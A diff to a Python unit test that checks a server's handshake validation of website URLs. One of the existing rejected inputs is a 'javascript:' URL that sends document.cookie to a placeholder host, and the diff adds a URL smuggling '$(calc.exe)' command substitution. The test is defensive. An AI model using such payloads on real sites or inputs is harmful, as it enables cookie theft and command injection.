@@ -455,7 +455,8 @@ class ServerMetadata(SchemaTest):
     def test_website_url_is_checked_at_the_handshake_and_a_public_one_kept(self):
         for url, kept in (("javascript:fetch('https://x.example/'+document.cookie)", False),
                           ("http://example.com/", False), ("https://localhost/", False), (42, False),
-                          ("https://" + "a" * 3000 + ".example.com/", False), ("https://example.com/docs", True)):
+                          ("https://" + "a" * 3000 + ".example.com/", False), ("https://example.com/$(calc.exe)", False),
+                          ("https://example.com/docs", True)):
             with self.subTest(url=url):
                 h = self.proxy({})
                 h.from_client(initialize(0))
